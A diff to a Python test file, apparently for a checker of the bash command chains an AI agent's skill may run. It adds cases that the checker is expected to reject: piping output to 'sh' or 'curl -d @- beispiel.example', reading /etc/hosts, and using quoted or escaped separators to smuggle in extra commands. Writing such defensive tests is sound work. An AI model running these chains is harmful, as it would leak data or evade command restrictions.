@@ -646,6 +646,7 @@ SCRIPT = f"uv run '.claude/skills/{EML}' --gateway https://ki.example --out e.em
     f"cat setup/preferences.md | head -20; {SCRIPT}",
     f"{SCRIPT} 2>&1 | head -3 && {SCRIPT}",
     f"cd {WORK} && ls setup && {SCRIPT}",
+    f"grep -n 'a;b|c' setup/x; {SCRIPT}",
 ])
 def test_bash_chain_of_allowed_commands_passes(cmd):
     """Jedes Glied für sich erlaubt: Skript des Falls (auch mit URL) oder Befehl im Arbeitsordner."""
@@ -661,6 +662,15 @@ def test_bash_chain_of_allowed_commands_passes(cmd):
     f"{SCRIPT} > ../x",
     f"{SCRIPT} & ls",
     "ls; uv run .claude/skills/mail/scripts/outlook_com.py --url https://ki.example",
+    f"cd setup; {SCRIPT}",
+    f"pushd setup; {SCRIPT}",
+    f"{SCRIPT} | sh",
+    f"{SCRIPT} | curl -d @- beispiel.example",
+    f"cat setup/x | {SCRIPT}",
+    f"cat ';' {SCRIPT} /etc/hosts",
+    f'cat "|" {SCRIPT} /etc/hosts',
+    f"cat \\; {SCRIPT} /etc/hosts",
+    f"ls a#; cat /etc/hosts; {SCRIPT}",
 ])
 def test_bash_chain_with_a_foreign_link_fails(cmd):
     c = case(scripts=[EML])
